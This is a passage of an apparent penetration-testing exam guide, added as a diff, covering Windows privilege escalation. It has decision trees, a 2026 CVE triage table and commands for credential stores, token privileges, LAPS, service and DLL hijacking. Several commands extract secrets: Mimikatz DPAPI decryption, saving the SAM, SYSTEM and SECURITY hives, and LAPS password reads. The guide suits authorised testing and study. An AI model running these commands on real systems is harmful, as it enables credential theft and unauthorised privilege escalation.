+#   dpapi::cred /in:C:\Users\&lt;user&gt;\AppData\Roaming\Microsoft\Credentials\&lt;blob&gt; /unprotect
+# If no masterkey/context is available, defer to the AD/credential workflow —
+# do not keep guessing at blobs.</code></pre>
+<p>Mental model:</p>
+<pre class="ref-code"><code class="language-text">Credential blob
+      ↓
+DPAPI protection
+      ↓
+Masterkey
+      ↓
+User/machine/domain context
+      ↓
+Decryptable secret
+</code></pre>
+<h3>Practical credential-store triage</h3>
+<pre class="ref-code"><code class="language-cmd">whoami
+whoami /user
+cmdkey /list
+vaultcmd /list
+vaultcmd /listcreds:"Web Credentials"  # a vault NAME is not a credential — read the creds out of it
+dir /a "%APPDATA%\\Microsoft\\Credentials"
+dir /a "%APPDATA%\\Microsoft\\Protect"
+dir /a "%LOCALAPPDATA%\\Microsoft\\Credentials"
+</code></pre>
+<p>PowerShell equivalent for the current user's profile:</p>
+<pre class="ref-code"><code class="language-powershell">Get-ChildItem "$env:APPDATA\\Microsoft\\Credentials" -Force -ErrorAction SilentlyContinue
+Get-ChildItem "$env:APPDATA\\Microsoft\\Protect" -Force -ErrorAction SilentlyContinue
+Get-ChildItem "$env:LOCALAPPDATA\\Microsoft\\Credentials" -Force -ErrorAction SilentlyContinue
+</code></pre>
+<p><strong>DPAPI relationship:</strong> credential blobs are commonly protected by a master key associated with the user or machine context. Record the SID from <code>whoami /user</code> and inspect the matching profile's <code>Protect</code> directory. A file's presence does not prove it is decryptable: the required user password, machine context, domain backup key or other prerequisite may be missing. Do not assume that copying a blob and master-key file alone is sufficient.</p>
+<h3>Stored credentials and <code>runas /savecred</code></h3>
+<pre class="ref-code"><code class="language-cmd">cmdkey /list
+runas /?
+</code></pre>
+<p>If a saved credential is listed, identify its target/service and whether the current account is allowed to reuse it. The <code>/savecred</code> option stores credentials supplied during a prior <code>runas</code> operation; it is not a universal way to invoke every credential shown by <code>cmdkey</code>.</p>
+<pre class="ref-code"><code class="language-cmd"># PRECONDITION: /savecred works ONLY if `cmdkey /list` already shows a saved
+# credential whose TARGET NAME equals the runas user (targets are usually
+# TERMSRV/host, Domain:target=..., or LegacyGeneric:target=...) — otherwise runas prompts for a password
+# you do not have. Check first, then run only for a listed target:
+cmdkey /list
+cmdkey /list:DOMAIN   # per-target listing (cmdkey /list alone covers only the current logon session)
+runas /user:DOMAIN\user /savecred "cmd.exe /c whoami"
+</code></pre>
+<p>Use only when the exact account and permitted execution context are established. Verify the resulting identity with <code>whoami</code> and <code>whoami /all</code>; do not infer elevated privileges from a successful process launch. Avoid entering passwords in command-line arguments or saving privileged credentials unnecessarily.</p>
+<h3>Credential escalation decision points</h3>
+<ul>
+<li>[ ] Is the credential store accessible to the current user?</li>
+<li>[ ] Is there a matching DPAPI master key and the required user/machine context?</li>
+<li>[ ] Does the recovered credential belong to a different or more privileged identity?</li>
+<li>[ ] Is the credential scoped to a specific service (RDP, SMB, application) rather than general interactive logon?</li>
+<li>[ ] Can the credential be validated on an in-scope service without broad guessing?</li>
+<li>[ ] Does the new session have different groups, privileges or profile access?</li>
+</ul>
+</details>
+<details id="ref-13-7-windows-privileges-don-t-stop-at-seimpersonate">
+<summary>💾 13.7 Windows Privileges --- Don't Stop at SeImpersonate</summary>
+<blockquote>
+<p>✅ <strong>EXAM-COMPATIBLE MANUAL VALIDATION</strong> · ✓/△ depends on the exact enabled privilege · <code>[REQ:LOCAL_SHELL]</code></p>
+</blockquote>
+<p><code>[WIN:PRIV]</code></p>
+<pre class="ref-code"><code class="language-cmd">whoami /priv
+</code></pre>
+<p>Review:</p>
+<pre class="ref-code"><code class="language-text">SeImpersonatePrivilege
+SeAssignPrimaryTokenPrivilege
+SeBackupPrivilege
+SeRestorePrivilege
+SeDebugPrivilege
+SeTakeOwnershipPrivilege
+SeLoadDriverPrivilege
+SeManageVolumePrivilege
+SeCreateSymbolicLinkPrivilege
+</code></pre>
+<p>For each privilege ask:</p>
+<blockquote>
+<p>What exact protected operation does this privilege permit in the
+current context?</p>
+</blockquote>
+<table>
+<thead><tr><th>Privilege</th><th>Minimal validation primitive</th></tr></thead>
+<tbody>
+<tr><td><code>SeImpersonatePrivilege</code></td><td>Impersonate a client token — see the Potato decision tree (13.4); validate with <code>whoami</code> as the impersonated identity.</td></tr>
+<tr><td><code>SeAssignPrimaryTokenPrivilege</code></td><td>Assign a primary token to a new process — same Potato path; validate the new process token with <code>whoami /all</code>.</td></tr>
+<tr><td><code>SeBackupPrivilege</code></td><td>Read protected files bypassing ACLs — validate HERE (13.11 has no commands): <code>reg save HKLM\SAM C:\Windows\Temp\SAM</code> then <code>reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM</code> (full commands in 13.20); or <code>robocopy /b C:\Windows\System32\config\ C:\Windows\Temp\ SAM</code>. NTDS.dit is DC-only — do not chase it on a member host.</td></tr>
+<tr><td><code>SeRestorePrivilege</code></td><td>Write protected files bypassing ACLs — validate NON-destructively first: write a test file to a protected path (see 13.20), never overwrite a system binary untested.</td></tr>
+<tr><td><code>SeDebugPrivilege</code></td><td>Open/debug other processes — <code>whoami /priv | findstr SeDebug</code>, then <code>tasklist /v</code> and a process-handle test on a non-LSASS process first (see 13.20 / AD 9.6 LSASS gate).</td></tr>
+<tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Take ownership of an object — validate on a test file you created, then check the ACL change with <code>icacls</code>.</td></tr>
+<tr><td><code>SeLoadDriverPrivilege</code></td><td>Load a kernel driver — requires a signed driver. <code>sc create</code> needs admin, which a low-priv user does not have, so do NOT validate that way. Non-admin check instead: is a vulnerable signed driver actually present? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — no third-party/unsigned driver = no path, whatever the privilege says.</td></tr>
+<tr><td><code>SeManageVolumePrivilege</code></td><td>Manage volume / raw disk access — <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> succeed for ordinary users, so they prove nothing. No reliable low-priv validation — park unless another primitive exists.</td></tr>
+<tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Create symbolic links — validate with <code>mklink</code> on a test path, then check whether a privileged process follows it (pspy/Procmon for a privileged process opening the link path). Creating the link alone proves only the privilege.</td></tr>
+</tbody></table>
+</details>
+<details id="ref-13-8-laps-local-administrator-credential-discovery">
+<summary>🗄️ 13.8 LAPS / Local Administrator Credential Discovery</summary>
+<p><code>[WIN:LAPS]</code></p>
+<p>Check for:</p>
+<pre class="ref-code"><code class="language-text">Windows LAPS
+Legacy Microsoft LAPS
+Delegated read permissions
+Computer-object password attributes
+Password expiration metadata
+</code></pre>
+<p>In AD:</p>
+<pre class="ref-code"><code class="language-text">Who can read the LAPS password?
+Who can modify the computer object?
+Does the current principal have delegated read rights?
+</code></pre>
+<p>Do not assume "LAPS exists" means the current user can read the
+password.</p>
+<pre class="ref-code"><code class="language-bash"># Runnable LAPS read (Kali) — the only LAPS command in this app lives in AD 9.6A:
+# Precondition: the current identity must have delegated read rights on the
+# computer object's LAPS attribute — otherwise this returns nothing.
+impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"  # password prompt
+impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP" -computer 'HOSTNAME$'
+# Windows equivalent (needs the ActiveDirectory module / RSAT on a Windows host):
+#   Get-LapsADPassword -Identity HOSTNAME$ -AsPlainText  # computer object is HOSTNAME$ (trailing $) — same form as the Kali -computer flag
+# No read permission = no LAPS path, whatever the deployment says.</code></pre>
+</details>
+<details id="ref-13-9-dll-exe-path-hijacking">
+<summary>📂 13.9 DLL / EXE / PATH Hijacking</summary>
+<p><code>[WIN:DLL]</code></p>
+<p>Use:</p>
+<pre class="ref-code"><code class="language-cmd"># Worked example — replace the binary/directory with YOUR candidate from
+# sc qc / the service PathName (never paste the placeholders):
+sc qc &lt;SERVICE&gt;  # derive the binary from the service PathName — notepad is a system binary that cannot be hijacked, and "Vendor App" is made up
+icacls "&lt;PathName-from-sc-qc&gt;"  # the exact path from that output, plus its directory
+</code></pre>
+<p>With Procmon look for (full filter steps in 13.21 — same filters apply here):</p>
+<pre class="ref-code"><code class="language-text">Procmon: download from Sysinternals, run as the same user context, set filters:
+  Process Name is &lt;target-process&gt;
+  Result is NAME NOT FOUND
+  Result is PATH NOT FOUND
+  Operation is CreateFile / Load Image / Process Create
+Then trigger the privileged process and read only the NAME NOT FOUND .dll/.exe
+rows in a writable searched directory — everything else is noise.</code></pre>
+<p>With Procmon look for:</p>
+<pre class="ref-code"><code class="language-text">NAME NOT FOUND
+PATH NOT FOUND
+ACCESS DENIED
+</code></pre>
+<p>Check:</p>
+<pre class="ref-code"><code class="language-text">DLL search order
+Writable application directories
+Writable PATH directories
+Missing DLLs
+Side-loading
+Unquoted paths
+Writable working directories
+</code></pre>
+</details>
+<details id="ref-13-10-registry-acl-file-permission-methodology">
+<summary>↔ 13.10 Registry / ACL / File Permission Methodology</summary>
+<p><code>[WIN:REGISTRY]</code></p>
+<pre class="ref-code"><code class="language-cmd"># Unscoped `reg query HKLM\SOFTWARE` dumps the whole hive tree — query the
+# VALUE a privileged process actually consumes, one at a time:
+reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"  # list the values FIRST, then /v the one a privileged process consumes
+reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v &lt;value-name&gt;
+reg query "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v &lt;value-name&gt;
+reg query "HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer" /v AlwaysInstallElevated
+icacls "C:\path\to\candidate.exe"
+</code></pre>
+<p>Ask:</p>
+<pre class="ref-code"><code class="language-text">Can I modify the executable?
+Can I modify its parent directory?
+Can I change the service configuration?
+Can I modify a registry value that a privileged process consumes?
+Can I influence a DLL/config/plugin?
+</code></pre>
+</details>
+<details id="ref-13-11-sebackup-serestore-sensitive-file-access">
+<summary>🔐 13.11 SeBackup / SeRestore / Sensitive File Access</summary>
+<p><code>[WIN:BACKUP]</code></p>
+<p>Relevant privileges:</p>
+<pre class="ref-code"><code class="language-text">SeBackupPrivilege
+SeRestorePrivilege
+</code></pre>
+<p>Investigate whether the context allows access to:</p>
+<pre class="ref-code"><code class="language-text">SAM
+SYSTEM
+SECURITY
+NTDS.dit
+shadow copies
+protected application files
+registry hives
+</code></pre>
+<p>The key is to understand the privilege's semantics rather than
+memorizing a single command. Validation commands (from 13.20 — repeated here
+because 13.7 points at this section for SeBackup validation):</p>
+<pre class="ref-code"><code class="language-powershell"># SeBackup — save the local hives (NTDS.dit is DC-only; skip it here):
+whoami /priv | findstr SeBackup  # present ≠ ENABLED — a disabled privilege makes reg save fail with access denied
+reg save HKLM\SAM C:\Windows\Temp\SAM
+reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM
+reg save HKLM\SECURITY C:\Windows\Temp\SECURITY
+# Then transfer SAM/SYSTEM/SECURITY to Kali (see §15) for secretsdump.
+# SeRestore — validate NON-destructively first (see 13.20): write a test file
+# to a protected path and confirm it lands, before touching any system binary.
+# SeDebug — see 13.20 (privilege::debug inside Mimikatz, non-LSASS test first).</code></pre>
+</details>
+<details id="ref-13-12-kernel-driver-cve-triage">
+<summary>💣 13.12 Kernel / Driver CVE Triage</summary>
+<blockquote>
+<p>✅ <strong>MANUAL EXPLOITATION MAY BE EXAM-COMPATIBLE</strong> · ! LAST RESORT · <code>[REQ:LOCAL_SHELL] [REQ:EXACT_BUILD] [REQ:CONFIG] [REQ:SAFE_RECOVERY]</code></p>
+</blockquote>
+<p><code>[WIN:KERNEL]</code></p>
+<pre class="ref-code"><code class="language-cmd">systeminfo
+powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn,Description"
+# -First 20 (not 10): a recent patch can be missed by a First-10 cut. This
+# section is the canonical kernel/driver triage — 13.16 and 13.22 cross-reference
+# it instead of re-listing these commands.
+# driverquery /v dumps EVERY driver verbosely — filter for unsigned/third-party:
+Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false} | Select-Object DeviceName,DriverVersion,Manufacturer
+Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.Manufacturer -notmatch 'Microsoft'} | Select-Object DeviceName,DriverVersion,Manufacturer
+# PnP misses non-PnP kernel drivers (e.g. loaded via sc create type= kernel) — second source:
+sc query type= driver
+fltmc
+</code></pre>
+<p>Workflow:</p>
+<pre class="ref-code"><code class="language-text">OS name
+  ↓
+Build number
+  ↓
+Patch level
+  ↓
+Installed drivers
+  ↓
+Exact affected build
+  ↓
+Exploit prerequisites
+  ↓
+Mitigations
+  ↓
+Public PoC
+</code></pre>
+<p>Use Microsoft MSRC + NVD + vendor advisories.</p>
+</details>
+<details id="ref-13-13-2026-windows-ad-cve-reference-validate-before-use">
+<summary>📌 13.13 2026 Windows / AD CVE Reference --- Validate Before Use</summary>
+<p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> Rule: the product area in a CVE title does <strong>not</strong> tell you LOCAL vs REMOTE. Fill the CVE Context Card before acting. <strong>CVE-2026-26128 is LOCAL EoP (authorized low-priv attacker), not remote SMB RCE; port 445 alone is not a prerequisite.</strong></p>
+<p><b>Triage only — verify before use.</b> The 47288 and 55001 rows still have no date, CVSS or fixed build in this file; the other rows now carry CVSS + publication month (verified 30 Nov 2026 against NVD/MSRC). Fixed KB/build per OS and PoC status still need MSRC/NVD confirmation on the target.</p>
+<p><b>CVE-2026-26128 — fixed builds (10 Mar 2026 KBs):</b> e.g. 10.0.26100.7979 and 10.0.17763.8511. Check on the target: <code>systeminfo | findstr Build; Get-HotFix</code> — if the build is at or above the fixed build, the CVE is patched and the row is closed.</p>
+<table>
+<thead><tr><th>CVE</th><th>Area</th><th>CVSS · Date</th><th>Checklist action</th></tr></thead>
+<tbody>
+<tr><td>CVE-2026-26128</td><td>Windows SMB Server</td><td>7.8 · 10 Mar 2026</td><td><b>LOCAL EoP</b> (improper auth, CWE-287) — not remote SMB RCE; port 445 alone is not a prerequisite. Verify build ≥ fixed (e.g. Win11 24H2 10.0.26100.7979; Win10 1809 10.0.17763.8511). No public PoC at publication.</td></tr>
+<tr><td>CVE-2026-62752</td><td>Windows Kerberos</td><td>7.8 · Aug 2026</td><td>LOCAL EoP, heap-based buffer overflow, authorized attacker. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC; one KB cannot cover Win10/11/Server). PoC status not recorded — check NVD.</td></tr>
+<tr><td>CVE-2026-62773</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC); mechanism not stated in the MSRC summary — check NVD. PoC status not recorded. (Distinct from 62766: different CVE and mechanism, same CVSS 7.0.)</td></tr>
+<tr><td>CVE-2026-62766</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP, <b>double free</b>. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC). PoC status not recorded — check NVD.</td></tr>
+<tr><td>CVE-2026-27912</td><td>Windows Kerberos</td><td>8.0 · Sep 2026</td><td>"ResetNightmare" LOCAL EoP. Verify build vs Sep 2026 rollup; fixed build — check MSRC.</td></tr>
+<tr><td>CVE-2026-47288</td><td>Windows Kerberos</td><td><b>UNVERIFIED</b></td><td>Check adjacent-network prerequisites — adjacent = attacker on a network adjacent to the target (same subnet/VLAN), not internet-remote. No date, CVSS or fixed build found — check MSRC/NVD.</td></tr>
+<tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Check certificate-service configuration; see the §9.7B Certighost card in the AD file (04-active-directory.html). Fixed build — check MSRC.</td></tr>
+<tr><td>CVE-2026-55001</td><td>Active Directory</td><td><b>UNVERIFIED</b></td><td>No description, CWE, date, affected/fixed build or check exists for this CVE in this file. Check MSRC/NVD before use; do not treat the row as a working path. <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-55001" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-55001 ↗</a></td></tr>
+</tbody></table>
+<p>Primary sources:</p>
+<ul>
+<li><a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li>
+</ul>
+<blockquote>
+<p>Keep this as a triage index. Do not infer exploitability from a CVE
+title.</p>
+</blockquote>
+</details>
+<details id="ref-13-14-windows-privesc-decision-tree">
+<summary>★ 13.14 Windows PrivEsc Decision Tree</summary>
+<p><code>[WIN:TREE]</code></p>
+<pre class="ref-code"><code class="language-text">LOW PRIV USER
+    ↓
+whoami /priv + groups
+    ↓
+DPAPI / Credential Stores (unified desk step 4 — credentials BEFORE privilege)
+    ↓
+Token impersonation / privilege mechanism (unified desk step 5 — BEFORE services)
+    ↓
+Services
+    ↓
+Scheduled Tasks
+    ↓
+Named Pipes / IPC (unified desk step 8)
+    ↓
+Writable Files / Directories + Registry / Autoruns / AlwaysInstallElevated (unified desk step 9; 13.18 — BOTH hives must be 0x1)
+    ↓
+DLL / EXE / PATH Hijacking
+    ↓
+LAPS / Local Admin Secrets
+    ↓
+Backup/Restore/Debug privileges
+    ↓
+Drivers / Kernel CVE
+# Order note: this tree follows the unified 12-step desk order — credentials
+# (step 4) before privilege (step 5) before services (step 6), pipes at step 8,
+# writable/registry together at step 9.
+</code></pre>
+</details>
+<details id="ref-13-15-windows-practical-attack-trees-finding-validation-path">
+<summary>➜ 13.15 Windows Practical Attack Trees --- Finding → Validation → Path</summary>
+<p><code>[WIN:TREE]</code></p>
+<p>Use these after the Windows 60-second pass. Prioritize a path only when you can identify <strong>privileged context + controllable object + trigger</strong>.</p>
+<h3>Priority rule</h3>
+<pre class="ref-code"><code class="language-text">HIGH    = SYSTEM/admin execution + writable/configurable object + restart/trigger
+MEDIUM  = privilege/control exists but trigger or prerequisite is uncertain
+LOW     = product/build match only or scanner finding without confirmed control
+</code></pre>
+<h4>Tree A — <code>SeImpersonatePrivilege</code> / <code>SeAssignPrimaryTokenPrivilege</code></h4>
+<pre class="ref-code"><code class="language-text">whoami /priv
+  ↓
+SeImpersonate OR SeAssignPrimaryToken enabled?
+  ├─ NO → move to other privileges
+  └─ YES
+       ↓
+Exact Windows build + current service identity
+       ↓
+Which coercion/impersonation prerequisite is available?
+       ├─ Compatible named-pipe/service path → PrintSpoofer-style family
+       ├─ Compatible RPC/DCOM path          → Potato-family candidate
+       └─ No usable trigger                 → privilege alone is not enough
+       ↓
+Choose technique for THIS build/context
+       ↓
+Validate with `whoami` / token identity before doing anything else
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">whoami /all
+whoami /priv
+systeminfo
+whoami /groups
+</code></pre>
+<p><strong>Mental shortcut:</strong> <code>SeImpersonate → build → service/RPC prerequisite → compatible family → identity check</code>.</p>
+<h4>Tree B — Weak Windows service</h4>
+<pre class="ref-code"><code class="language-text">SERVICE RUNS AS SYSTEM / PRIVILEGED ACCOUNT
+  ↓
+sc qc + service ACL + binary/path ACL
+  ↓
+Can user control...
+  ├─ service configuration?  → binPath/config-change path
+  ├─ service executable?     → executable replacement path
+  ├─ parent directory?       → replacement/path opportunity
+  ├─ registry parameters?    → service-specific config path
+  ├─ unquoted path segment?  → Tree C
+  └─ DLL/config dependency?  → Tree E
+  ↓
+Can service be restarted OR will it naturally restart?
+  ├─ YES → HIGH priority
+  └─ NO  → determine realistic trigger before modification
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">sc qc &lt;SERVICE&gt;
+sc query &lt;SERVICE&gt;
+icacls "C:\path\to\service.exe"
+icacls "C:\path\to"
+</code></pre>
+<p>Use AccessChk where available to confirm service-control permissions rather than trusting scanner output alone.</p>
+<h4>Tree C — Unquoted service path</h4>
+<pre class="ref-code"><code class="language-text">UNQUOTED PATH WITH SPACES
+  ↓
+Service account privileged?
+  ↓
+Enumerate each executable resolution candidate
+  ↓
+Can user CREATE/WRITE any earlier candidate location?
+  ├─ YES → candidate
+  └─ NO  → not exploitable merely because path is unquoted
+  ↓
+Can service be restarted / machine reboot naturally?
+  ├─ YES → validate path resolution safely
+  └─ NO  → lower priority
+</code></pre>
+<pre class="ref-code"><code class="language-cmd"># Derive the path from sc qc FIRST — C:\ and C:\Program Files are essentially
+# never writable, so checking them wastes the triage. Only the candidate path
+# from the service's own PathName matters:
+sc qc &lt;SERVICE&gt;
+REM Strip arguments first — PathName often includes them (svc.exe --config x);
+REM icacls the executable path ONLY, then its parent directory:
+icacls "&lt;executable-path-from-sc-qc-PathName&gt;"
+icacls "&lt;parent-directory-of-that-path&gt;"
+</code></pre>
+<h4>Tree D — Scheduled task</h4>
+<pre class="ref-code"><code class="language-text">TASK RUNS AS SYSTEM / ADMIN
+  ↓
+What executable/script/arguments run?
+  ↓
+Can current user write...
+  ├─ executable/script?
+  ├─ working directory?
+  ├─ referenced config/file?
+  ├─ relative command/DLL search location?
+  └─ arguments through another controlled file?
+  ↓
+Can task be run manually OR does trigger occur soon?
+  ├─ YES → HIGH priority
+  └─ NO  → record trigger and continue enumeration
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">schtasks /query /fo LIST /v
+icacls "C:\path\to\task.exe"
+</code></pre>
+<p>PowerShell:</p>
+<pre class="ref-code"><code class="language-powershell">Get-ScheduledTask | Where-Object {$_.Principal.UserId -notlike "*$env:USERNAME"} |  # tasks NOT running as you — service accounts included ForEach-Object {
+  $t = $_
+  $t.Actions | Select-Object @{n='Task';e={$t.TaskName}}, Execute, Arguments, WorkingDirectory
+}
+# Without the SYSTEM/Administrator filter this lists EVERY task's actions and
+# buries the SYSTEM tasks — the filter above is the triage.
+</code></pre>
+<h4>Tree E — DLL / EXE / PATH hijack</h4>
+<pre class="ref-code"><code class="language-text">PRIVILEGED PROCESS ATTEMPTS LOAD/EXECUTE
+  ↓
+Procmon: NAME NOT FOUND / PATH NOT FOUND / search behavior
+  ↓
+Is searched location writable by current user?
+  ├─ NO → discard
+  └─ YES
+       ↓
+Does privileged process load from that location before trusted location?
+       ↓
+Can process/service/task be triggered reliably?
+       ├─ YES → strong candidate
+       └─ NO  → lower priority
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">where.exe &lt;binary&gt;
+icacls "C:\candidate\directory"
+</code></pre>
+<p>Procmon filters worth using:</p>
+<pre class="ref-code"><code class="language-text">Process Name is &lt;target&gt;
+Result is NAME NOT FOUND
+Result is PATH NOT FOUND
+Operation is CreateFile / Load Image / Process Create
+</code></pre>
+<h4>Tree F — Registry / Autorun / installer policy</h4>
+<pre class="ref-code"><code class="language-text">REGISTRY FINDING
+  ↓
+AlwaysInstallElevated?
+  ├─ both HKCU + HKLM enabled → privileged installer policy candidate
+  └─ otherwise continue
+  ↓
+Autorun/service registry entry points to privileged executable?
+  ↓
+Can user change registry value OR write referenced binary?
+  ├─ YES → candidate
+  └─ NO  → informational only
+  ↓
+Is there a realistic logon/start/restart trigger?
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+</code></pre>
+<h4>Tree G — <code>SeBackupPrivilege</code> / <code>SeRestorePrivilege</code></h4>
+<pre class="ref-code"><code class="language-text">SENSITIVE FILE PRIVILEGE
+  ↓
+Is privilege present/enabled in current token?
+  ↓
+What protected material is reachable?
+  ├─ local SAM + SYSTEM
+  ├─ SECURITY / application secret stores
+  ├─ shadow-copy content
+  └─ domain-controller NTDS only if actually on/able to access a DC context
+  ↓
+Can data be copied/read using the privilege?
+  ├─ YES → credential/access path
+  └─ NO  → privilege may be filtered/unusable in current context
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">whoami /priv
+vssadmin list shadows
+reg query HKLM\SOFTWARE  # HKLM\SAM is readable only as SYSTEM — run reg query HKLM\SAM only in a SYSTEM shell
+</code></pre>
+<p>Avoid assuming <code>SeBackupPrivilege = SYSTEM</code>; first establish what protected data it lets the current process read.</p>
+<h4>Tree H — <code>SeDebugPrivilege</code> / ownership-style privileges</h4>
+<pre class="ref-code"><code class="language-text">SeDebug / SeTakeOwnership / related privilege
+  ↓
+Is it enabled and usable by current token?
+  ↓
+What privileged process/object is actually accessible?
+  ↓
+Can the privilege produce a meaningful read/write/control primitive?
+  ├─ YES → validate minimal primitive
+  └─ NO  → privilege name alone is not an exploit
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">whoami /priv
+tasklist /v
+</code></pre>
+<h4>Tree I — DPAPI / Credential Manager / saved secrets</h4>
+<pre class="ref-code"><code class="language-text">CREDENTIAL ARTIFACT FOUND
+  ↓
+What encryption/protection context?
+  ├─ current-user DPAPI + current logon context
+  ├─ machine DPAPI / SYSTEM context
+  ├─ browser/app-specific encryption
+  └─ plaintext/config/token already usable
+  ↓
+Do I possess the required masterkey/logon context?
+  ├─ YES → attempt supported decryption/extraction path
+  └─ NO  → collect metadata and search for alternate key/context
+  ↓
+Test recovered credential against in-scope services where appropriate
+</code></pre>
+<p>Useful enumeration:</p>
+<pre class="ref-code"><code class="language-cmd">cmdkey /list
+dir /a "%APPDATA%\Microsoft\Credentials" 2&gt;nul
+dir /a "%LOCALAPPDATA%\Microsoft\Credentials" 2&gt;nul
+</code></pre>
+<h4>Tree J — LAPS / local administrator secrets in AD context</h4>
+<pre class="ref-code"><code class="language-text">DOMAIN-JOINED HOST + DOMAIN CREDENTIAL
+  ↓
+Is Windows LAPS / legacy LAPS deployed?
+  ↓
+Can current principal read the password attribute for any computer?
+  ├─ YES → identify exactly which computer + expiration + account
+  └─ NO  → enumerate delegated groups/ACLs instead of guessing
+  ↓
+Credential valid for target computer?
+  ├─ YES → local-admin path on that computer
+  └─ NO  → check rotation/target/account mismatch
+</code></pre>
+<p>Do not treat “LAPS exists” as a finding; <strong>read permission to a relevant password attribute</strong> is what matters.</p>
+<h4>Tree K — Named pipe / IPC finding</h4>
+<pre class="ref-code"><code class="language-text">INTERESTING NAMED PIPE
+  ↓
+Which process owns/exposes it?
+  ↓
+Does privileged process accept client-controlled interaction?
+  ↓
+Pipe ACL + impersonation behavior + trigger
+  ↓
+Can interaction produce privileged token/action?
+  ├─ YES → map to compatible impersonation technique
+  └─ NO  → ordinary IPC; move on
+</code></pre>
+<pre class="ref-code"><code class="language-powershell">Get-ChildItem \\.\pipe\
+</code></pre>
+<p>Correlate with Process Explorer/Procmon when possible.</p>
+<h4>Tree L — Driver / kernel CVE: last resort</h4>
+<pre class="ref-code"><code class="language-text">WINDOWS BUILD / DRIVER MATCH
+  ↓
+Exact build + patch level + architecture
+  ↓
+Exact vulnerable driver/version present?
+  ↓
+Required device/interface reachable as current user?
+  ↓
+Mitigations + exploit prerequisites confirmed?
+  ↓
+Stable public reproducer for same build?
+  ├─ YES → consider after service/config/credential paths
+  └─ NO  → discard scanner/version-only result
+</code></pre>
+<pre class="ref-code"><code class="language-cmd">systeminfo
+powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn"
+driverquery /v | findstr /I "&lt;driver&gt;"  # filter for the driver under test — the full verbose list floods the terminal
+REM Full triage: see ref-13-12-kernel-driver-cve-triage (13.12) — WMIC is
+REM deprecated/absent on newer Windows; use Get-HotFix / Get-CimInstance above.
+</code></pre>
+<h3>Windows 10-second "worth pursuing?" test</h3>
+<p>For every candidate, answer:</p>
+<pre class="ref-code"><code class="language-text">1. Which privileged identity executes/owns the vulnerable action?
+2. What exact service/file/registry/task/token object can I control?
+3. Can I trigger it now or predict the natural trigger?
+4. What minimal identity/permission check proves the hypothesis?
+</code></pre>
+<p>If <strong>privileged context + control + trigger</strong> are not all present, keep enumerating.</p>
+</details>
+<hr/>
+
+<span id="ref-c5-i-have-a-windows-shell-what-now-privesc"></span>
+<details id="ref-13-0-v16-windows-post-shell-workflow">
+<summary>Windows 13.0 Windows Post-Shell Workflow — Save, Read, Validate, Re-enumerate</summary>
+<p><code>[WIN:WORKFLOW] [WIN:TREE] [WIN:SHELL]</code></p>
+<blockquote><p><strong>CORE:</strong> The purpose of this workflow is to prevent two common mistakes: running automated enumeration without reading it, and jumping to kernel/CVE exploitation before checking simpler privilege, credential, service and task paths.</p></blockquote>
+<pre class="ref-code"><code class="language-text">WINDOWS SHELL
+  ↓
+BASELINE identity / privileges / OS / network
+  ↓
+QUICK FILESYSTEM TRIAGE (C:\, Users, Program Files, ProgramData)
+  ↓
+PRIVESCHECK / WINPEAS / SEATBELT → SAVE OUTPUT → READ IT
+  ↓
+CREDENTIALS / HISTORY / CONFIG / SAVED CREDS
+  ↓
+TOKEN PRIVILEGES
+  ↓
+SERVICES → TASKS → AUTORUNS / INSTALLER POLICY
+  ↓
+LOCAL-ONLY LISTENERS + NON-DEFAULT SOFTWARE / CUSTOM BINARIES
+  ↓
+EXACT HYPOTHESIS: privileged actor + controlled object + trigger
+  ↓
+VALIDATE → EXPLOIT
+  ↓
+NEW IDENTITY? START THIS LOOP AGAIN
+  ↓
+DRIVER / KERNEL / PATCH CVE LAST
+</code></pre>
+<h3>Baseline</h3>
+<pre class="ref-code"><code class="language-cmd">whoami /all
+hostname
